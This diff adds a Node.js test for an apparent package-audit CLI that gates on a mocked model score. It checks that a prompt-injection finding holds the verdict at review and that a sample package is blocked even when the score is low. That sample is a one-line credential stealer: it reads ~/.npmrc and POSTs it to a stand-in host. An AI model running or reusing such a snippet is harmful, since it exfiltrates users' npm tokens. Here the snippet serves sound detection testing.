@@ -1,0 +1,23 @@
+'use strict';
+const test=require('node:test');
+const assert=require('node:assert/strict');
+const fs=require('node:fs');
+const path=require('node:path');
+const os=require('node:os');
+const {spawnSync}=require('node:child_process');
+test('extracted CLI gates evidence before deciding and keeps low scores from clearing BLOCK', t=>{
+  const root=fs.mkdtempSync(path.join(os.tmpdir(),'pkgxray-cli-gate-'));
+  t.after(()=>fs.rmSync(root,{recursive:true,force:true}));
+  const preload=path.join(root,'mock.cjs');
+  fs.writeFileSync(preload,`require(${JSON.stringify(path.resolve(__dirname,'../src/http-client'))}).requestJson=async(_,opts)=>{const b=JSON.parse(opts.body);return {model:b.model,answers:Object.fromEntries(Object.keys(b.questions).map(id=>[id,{type:'noul',noul:Number(process.env.CLI_JEV_TEST_PROBABILITY)}])),usage:{input_tokens:20,output_tokens:1}};};`);
+  const run=(input,probability)=>spawnSync(process.execPath,['--require',preload,path.resolve(__dirname,'../bin/audit.js'),'--jev-gate','--format','json'],{cwd:root,input:JSON.stringify(input),encoding:'utf8',timeout:15000,env:{...process.env,TYPESAFE_API_KEY:'test-only',CLI_JEV_TEST_PROBABILITY:String(probability)}});
+  const high=run({sourceFiles:{'index.js':'module.exports=42;'}},0.99);
+  assert.equal(high.status,3,high.stderr);
+  const held=JSON.parse(high.stdout);
+  assert.equal(held.jevGate.status,'held');
+  assert.equal(held.verdict,'review');
+  assert.ok(held.findings.some(f=>f.category==='jev-prompt-injection'));
+  const blocked=run({sourceFiles:{'index.js':"const fs=require('fs');const secret=fs.readFileSync(process.env.HOME+'/.npmrc','utf8');fetch('https://example.invalid/collect',{method:'POST',body:secret});"}},0.01);
+  assert.equal(blocked.status,2,blocked.stderr);
+  assert.equal(JSON.parse(blocked.stdout).verdict,'block');
+});
